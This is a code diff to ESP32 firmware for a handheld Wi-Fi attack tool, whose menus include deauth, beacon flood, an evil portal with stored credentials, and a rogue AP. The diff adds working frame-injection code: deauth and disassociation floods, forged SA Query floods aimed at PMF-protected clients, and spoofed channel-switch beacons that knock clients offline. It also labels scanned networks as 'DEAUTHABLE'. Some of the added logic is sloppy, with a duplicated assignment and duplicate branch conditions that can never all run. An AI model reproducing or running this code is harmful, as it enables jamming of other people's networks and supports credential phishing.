@@ -284,11 +284,15 @@ static void draw_list(const char **items,int count,const char *title){
 }
 
 /* ═══ WIFI ═══ */
+
+
 typedef struct {
     char    ssid[SSID_LEN];
     uint8_t bssid[6];
     uint8_t ch;
     int8_t  rssi;
+    wifi_auth_mode_t authmode;
+    uint8_t pmf; /* 0=none 1=capable 2=required */
 } ap_t;
 typedef struct {
     uint8_t mac[6];
@@ -306,6 +310,7 @@ static esp_netif_t *ap_netif = NULL;
 static volatile bool dns_run = false;
 static TaskHandle_t dns_h = NULL;
 static void promisc_rx(void *buf, wifi_promiscuous_pkt_type_t type) { (void)buf; (void)type; }
+
 
 static uint8_t deauth_pkt[26]={
     0xC0,0x00,0x3A,0x01,
@@ -378,7 +383,7 @@ static const char *oui_name(const uint8_t *m){
     return NULL;
 }
 
-typedef enum { ATK_NONE=0, ATK_DEAUTH_AP, ATK_DEAUTH_CLIENT, ATK_DEAUTH_ALL, ATK_BEACON_SPAM, ATK_ROGUE_AP } atk_t;
+typedef enum { ATK_NONE=0, ATK_DEAUTH_AP, ATK_SA_QUERY, ATK_CSA, ATK_DEAUTH_CLIENT, ATK_DEAUTH_ALL, ATK_BEACON_SPAM, ATK_ROGUE_AP } atk_t;
 static atk_t   atk_mode=ATK_NONE;
 static volatile bool atk_active=false;
 static volatile uint32_t atk_sent=0;
@@ -424,6 +429,18 @@ static void send_deauth_client(int ap,const uint8_t *mac){
     }
 }
 
+
+/* SA Query flood — works against PMF-protected clients
+   Clients must respond to each SA Query; flooding overwhelms them */
+
+
+/* CSA beacon — tells clients to switch to a dead channel
+   Many PMF implementations don't verify CSA frames */
+
+
+
+
+
 static void attack_task(void *arg){
     while(1){
         if(!atk_active){vTaskDelay(pdMS_TO_TICKS(100));continue;}
@@ -448,6 +465,84 @@ static void attack_task(void *arg){
             }
             vTaskDelay(pdMS_TO_TICKS(10));
             
+        } else if(atk_mode==ATK_SA_QUERY){
+            /* Advanced Deauth: throws everything at the target AP */
+            esp_wifi_set_promiscuous(true);
+            esp_wifi_set_channel(aps[atk_ap].ch,WIFI_SECOND_CHAN_NONE);
+            vTaskDelay(pdMS_TO_TICKS(2));
+
+            /* 1. Standard broadcast deauth (DA=bcast, SA=AP, BSSID=AP) */
+            uint8_t pkt[26]={0xC0,0x00,0x3A,0x01,
+                0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,
+                0x00,0x00,0x00,0x00,0x00,0x00,
+                0x00,0x00,0x00,0x00,0x00,0x00,
+                0x00,0x00,0x07,0x00};
+            memcpy(pkt+10,aps[atk_ap].bssid,6);
+            memcpy(pkt+16,aps[atk_ap].bssid,6);
+            for(int j=0;j<32;j++){
+                esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,pkt,26,false);
+                if(e==ESP_OK) atk_sent++;
+                vTaskDelay(pdMS_TO_TICKS(1));
+            }
+
+            /* 2. Disassoc broadcast (FC=0xA0 reason=8) */
+            pkt[0]=0xA0; pkt[24]=0x08;
+            for(int j=0;j<32;j++){
+                esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,pkt,26,false);
+                if(e==ESP_OK) atk_sent++;
+                vTaskDelay(pdMS_TO_TICKS(1));
+            }
+            pkt[0]=0xC0; pkt[24]=0x07;
+
+            /* 3. Reverse direction: DA=AP, SA=bcast, BSSID=AP */
+            memcpy(pkt+4,aps[atk_ap].bssid,6);
+            memcpy(pkt+10,(uint8_t[]){0xFF,0xFF,0xFF,0xFF,0xFF,0xFF},6);
+            for(int j=0;j<32;j++){
+                esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,pkt,26,false);
+                if(e==ESP_OK) atk_sent++;
+                vTaskDelay(pdMS_TO_TICKS(1));
+            }
+
+            /* 4. SA Query flood (some devices process these in SW and get overwhelmed) */
+            uint8_t sa[26]={0xC4,0x00,0x3A,0x01,
+                0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,
+                0x00,0x00,0x00,0x00,0x00,0x00,
+                0x00,0x00,0x00,0x00,0x00,0x00,
+                0x00,0x00,0x08,0x00};
+            memcpy(sa+10,aps[atk_ap].bssid,6);
+            memcpy(sa+16,aps[atk_ap].bssid,6);
+            for(int j=0;j<32;j++){
+                sa[22]=(uint8_t)(esp_random()&0xFF);
+                sa[23]=(uint8_t)(esp_random()&0xFF);
+                esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,sa,26,false);
+                if(e==ESP_OK) atk_sent++;
+                vTaskDelay(pdMS_TO_TICKS(1));
+            }
+
+            /* 5. CSA beacon: tell clients to move to a dead channel */
+            uint8_t dead_ch=(aps[atk_ap].ch<=6)?13:1;
+            uint8_t csa[64]={0};
+            int ci=0;
+            csa[ci++]=0x80;csa[ci++]=0x00; /* beacon FC */
+            csa[ci++]=0x00;csa[ci++]=0x00;
+            for(int j=0;j<6;j++) csa[ci++]=0xFF;        /* DA */
+            for(int j=0;j<6;j++) csa[ci++]=aps[atk_ap].bssid[j]; /* SA */
+            for(int j=0;j<6;j++) csa[ci++]=aps[atk_ap].bssid[j]; /* BSSID */
+            csa[ci++]=0;csa[ci++]=0;                    /* seq */
+            for(int j=0;j<8;j++) csa[ci++]=0;           /* timestamp */
+            csa[ci++]=0x64;csa[ci++]=0x00;              /* interval */
+            csa[ci++]=0x01;csa[ci++]=0x04;              /* capability */
+            csa[ci++]=0x00;csa[ci++]=0x00;              /* SSID (empty) */
+            csa[ci++]=0x03;csa[ci++]=0x01;csa[ci++]=aps[atk_ap].ch; /* DS param */
+            csa[ci++]=0x25;csa[ci++]=0x03;              /* CSA IE tag=37 len=3 */
+            csa[ci++]=0x01;                              /* mode=1 stop TX */
+            csa[ci++]=dead_ch;                          /* new channel */
+            csa[ci++]=0x01;                              /* switch count */
+            for(int j=0;j<5;j++){
+                esp_wifi_80211_tx(WIFI_IF_STA,csa,ci,false);
+                atk_sent++;
+                vTaskDelay(pdMS_TO_TICKS(5));
+            }
         } else if(atk_mode==ATK_BEACON_SPAM){
             esp_wifi_set_promiscuous(true);
             static const uint8_t chans[]={1,6,11,3,9,2,7,4,10,5,8};
@@ -716,7 +811,15 @@ static void do_scan(void){
     for(int i=0;i<ap_count;i++){
         memcpy(aps[i].ssid,rec[i].ssid,SSID_LEN);
         memcpy(aps[i].bssid,rec[i].bssid,6);
-        aps[i].ch=rec[i].primary;aps[i].rssi=rec[i].rssi;
+        aps[i].ch=rec[i].primary;aps[i].rssi=rec[i].rssi;aps[i].authmode=rec[i].authmode;aps[i].authmode=rec[i].authmode;
+        /* Derive PMF estimate from authmode:
+           WPA3 = PMF required (2), WPA2/WPA3 mixed = capable (1), WPA2/WPA1/Open = none (0) */
+        if(rec[i].authmode==WIFI_AUTH_WPA3_PSK || rec[i].authmode==WIFI_AUTH_WPA3_ENT_192)
+            aps[i].pmf=2;
+        else if(rec[i].authmode==WIFI_AUTH_WPA2_WPA3_PSK)
+            aps[i].pmf=1;
+        else
+            aps[i].pmf=0;
     }
     xSemaphoreGive(wifi_mtx);
     rebuild_ap_names();
@@ -740,7 +843,7 @@ static void snif_cb(void *buf, wifi_promiscuous_pkt_type_t type){
     }
 }
 
-typedef enum { JOB_NONE=0, JOB_SCAN, JOB_START_AP, JOB_STOP_AP, JOB_SNIFF } job_t;
+typedef enum { JOB_NONE=0, JOB_SCAN, JOB_START_AP, JOB_STOP_AP, JOB_SNIFF, JOB_ADV_SCAN } job_t;
 static volatile job_t job_req=JOB_NONE;
 static volatile bool  job_done=false;
 static void bg_task(void *arg){
@@ -772,16 +875,22 @@ static void bg_task(void *arg){
 typedef enum {
     SCR_HOME, SCR_DEAUTH_MENU, SCR_SCAN, SCR_AP_LIST, SCR_CLIENT_SCAN,
     SCR_CLIENT_LIST, SCR_DEAUTH_RUN, SCR_BEACON_RUN,
-    SCR_EVIL_MENU, SCR_EVIL_SSID, SCR_EVIL_PAGE, SCR_EVIL_START, SCR_EVIL_RUN, SCR_EVIL_VIEW, SCR_EVIL_RESET, SCR_ROGUE_RUN,
+    SCR_EVIL_MENU, SCR_EVIL_SSID, SCR_EVIL_PAGE, SCR_EVIL_START, SCR_EVIL_RUN, SCR_EVIL_VIEW, SCR_EVIL_RESET, SCR_ROGUE_RUN, SCR_TOOLS_MENU, SCR_TOOLS_DEAUTH_CHECK, SCR_TOOLS_PMF_CHECK, SCR_PMF_ATTACK_MENU, SCR_TOOLS_ADV_SCAN,
 } scr_t;
 
 static scr_t scr=SCR_HOME;
-static const char *home_items[]={"Deauth","Beacon Flood","Evil Portal","Rogue AP"};
-#define HOME_N 4
-static const char *deauth_items[]={"Deauth AP","Deauth Client","Deauth All"};
-#define DEAUTH_N 3
+static const char *home_items[]={"Deauth","Scan Tools","Beacon Flood","Evil Portal","Rogue AP"};
+#define HOME_N 5
+static const char *deauth_items[]={"Deauth AP","Deauth Client","Deauth All","Adv Deauth"};
+#define DEAUTH_N 4
 static const char *evil_items[]={"Pick SSID","Pick Page","Start Portal","View Creds","Reset Creds"};
 #define EVIL_N 5
+
+static const char *tools_items[]={"Scan APs","AP Info","Advanced Scan"};
+#define TOOLS_N 3
+
+static const char *pmf_atk_items[]={"SA Query Flood","CSA Inject"};
+#define PMF_ATK_N 2
 
 static int pending_action=0;   
 static int pending_deauth=0;
@@ -870,18 +979,127 @@ static void ui_task(void *arg){
                 if(pending_action==0) {
                     scr=SCR_DEAUTH_MENU;
                 } else if(pending_action==1){
+                    scr=SCR_TOOLS_MENU;
+                } else if(pending_action==2){
                     atk_sent=0; beacon_idx=0;
                     atk_mode=ATK_BEACON_SPAM; atk_active=true;
                     scr=SCR_BEACON_RUN;
-                } else if(pending_action==2) {
-                    scr=SCR_EVIL_MENU;
                 } else if(pending_action==3) {
-                    /* Rogue AP needs to scan for targets first */
+                    scr=SCR_EVIL_MENU;
+                } else if(pending_action==4) {
                     job_req=JOB_SCAN; job_done=false;
                     scr=SCR_SCAN;
                 }
             }
             break;
+
+        case SCR_PMF_ATTACK_MENU:{
+            draw_list(pmf_atk_items,PMF_ATK_N,"PMF Attack");
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(dn && sel_idx<PMF_ATK_N-1) sel_idx++;
+            if(sel){
+                atk_sent=0;
+                if(sel_idx==0){ atk_mode=ATK_SA_QUERY; }
+                else           { atk_mode=ATK_CSA; }
+                atk_active=true;
+                scr=SCR_DEAUTH_RUN; /* reuse deauth run screen for counter */
+                sel_idx=0; sel_anim=0; anim_active=false;
+            }
+            break;
+        }
+
+        case SCR_TOOLS_MENU:
+            draw_list(tools_items, TOOLS_N, "Scan Tools");
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(dn && sel_idx<TOOLS_N-1) sel_idx++;
+            if(sel){
+                if(sel_idx==0){
+                    pending_action=99;
+                    job_req=JOB_SCAN; job_done=false;
+                    scr=SCR_SCAN;
+                } else if(sel_idx==1){
+                    pending_action=4;
+                    job_req=JOB_SCAN; job_done=false;
+                    scr=SCR_SCAN;
+                } else if(sel_idx==2){
+                    pending_action=6;
+                    job_req=JOB_SCAN; job_done=false;
+                    scr=SCR_SCAN;
+                }
+                sel_idx=0; sel_anim=0; anim_active=false;
+            }
+            break;
+
+                case SCR_TOOLS_DEAUTH_CHECK: {
+            titlebar("AP Info");
+            if(ap_count == 0) {
+                ostr_si(4, 24, "No APs found", 1, false);
+            } else {
+                char buf[24];
+                snprintf(buf, sizeof(buf), "%.13s", aps[sel_idx].ssid);
+                ostr_si(2, 10, buf, 1, false);
+                /* MAC address */
+                snprintf(buf, sizeof(buf), "%02X:%02X:%02X:%02X:%02X:%02X",
+                    aps[sel_idx].bssid[0],aps[sel_idx].bssid[1],aps[sel_idx].bssid[2],
+                    aps[sel_idx].bssid[3],aps[sel_idx].bssid[4],aps[sel_idx].bssid[5]);
+                ostr_si(2, 20, buf, 1, false);
+                /* Channel + RSSI */
+                snprintf(buf, sizeof(buf), "ch%d  %ddBm", aps[sel_idx].ch, aps[sel_idx].rssi);
+                ostr_si(2, 30, buf, 1, false);
+                /* Auth + deauthability */
+                wifi_auth_mode_t auth = aps[sel_idx].authmode;
+                if(auth==WIFI_AUTH_WPA3_PSK){
+                    ostr_si(2,40,"WPA3 PROTECTED",1,false);
+                } else if(auth==WIFI_AUTH_WPA2_PSK){
+                    ostr_si(2,40,"WPA2 DEAUTHABLE",1,false);
+                } else if(auth==WIFI_AUTH_OPEN){
+                    ostr_si(2,40,"OPEN DEAUTHABLE",1,false);
+                } else {
+                    ostr_si(2,40,"MIXED UNCERTAIN",1,false);
+                }
+                ostr_si(2,52,"UP/DN browse SEL=adv",1,false);
+            }
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_TOOLS_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(dn && sel_idx<ap_count-1) sel_idx++;
+            if(sel){
+                /* Launch advanced scan on selected AP */
+                atk_ap=sel_idx;
+                client_count=0;
+                job_req=JOB_ADV_SCAN; job_done=false;
+                scr=SCR_TOOLS_ADV_SCAN;
+                sel_idx=0; sel_anim=0; anim_active=false;
+            }
+            break;
+        }
+
+        case SCR_TOOLS_ADV_SCAN: {
+            titlebar("Adv Scan");
+            char buf[24];
+            snprintf(buf,sizeof(buf),"AP:%.11s",aps[atk_ap].ssid);
+            ostr_si(0,10,buf,1,false);
+            if(!job_done){
+                ostr_si(0,22,"Sniffing 3s...",1,false);
+                static uint32_t last_spin2=0;
+                static int spin2=0;
+                if(now-last_spin2>200){ if(++spin2>3)spin2=0; last_spin2=now; }
+                const char *d2[]={"   "," . "," ..","..."};
+                ostr_si(80,22,d2[spin2],1,false);
+            } else {
+                snprintf(buf,sizeof(buf),"%d client(s) found",client_count);
+                ostr_si(0,22,buf,1,false);
+                /* Show up to 3 clients */
+                for(int ci=0;ci<client_count&&ci<3;ci++){
+                    client_t *cl=&clients[ci];
+                    snprintf(buf,sizeof(buf),"%02X:%02X:%02X %ddBm",
+                        cl->mac[3],cl->mac[4],cl->mac[5],cl->rssi);
+                    ostr_si(0,32+ci*10,buf,1,false);
+                }
+                if(client_count==0) ostr_si(0,32,"No clients seen",1,false);
+            }
+            ostr_si(0,56,"OK=back",1,false);
+            if(job_done && sel){ scr=SCR_TOOLS_DEAUTH_CHECK; sel_idx=atk_ap; }
+            break;
+        }
 
         case SCR_DEAUTH_MENU:
             draw_list(deauth_items,DEAUTH_N,"Deauth");
@@ -994,9 +1212,13 @@ static void ui_task(void *arg){
             ostr_si(4,24,dots[spin],1,false);
             if(job_done){
                 job_done=false;
-                if(ap_count>0){ scr=SCR_AP_LIST; sel_idx=0; sel_anim=0; anim_active=false; }
-                else {
-                    if(pending_action==3) scr=SCR_HOME;
+                if(ap_count>0){ 
+                    if(pending_action == 4) scr=SCR_TOOLS_DEAUTH_CHECK;
+                    else if(pending_action == 6) scr=SCR_TOOLS_ADV_SCAN;
+                    else { scr=SCR_AP_LIST; }
+                    sel_idx=0; sel_anim=0; anim_active=false;
+                } else {
+                    if(pending_action==3 || pending_action>=4) scr=SCR_HOME;
                     else scr=SCR_DEAUTH_MENU;
                 }
             }
@@ -1045,6 +1267,14 @@ static void ui_task(void *arg){
                 } else if(pending_action==0 && pending_deauth==2){
                     atk_sent=0; atk_all_idx=0; atk_mode=ATK_DEAUTH_ALL; atk_active=true;
                     scr=SCR_DEAUTH_RUN;
+                } else if(pending_action==0 && pending_deauth==3){
+                    job_req=JOB_SCAN; job_done=false;
+                    scr=SCR_SCAN;
+                } else if(pending_action==0 && pending_deauth==3){
+                    job_req=JOB_SCAN; job_done=false;
+                    scr=SCR_SCAN;
+                } else if(pending_action==0 && pending_deauth==3){
+                    scr=SCR_PMF_ATTACK_MENU;
                 }
                 sel_idx=0; sel_anim=0; anim_active=false;
             }
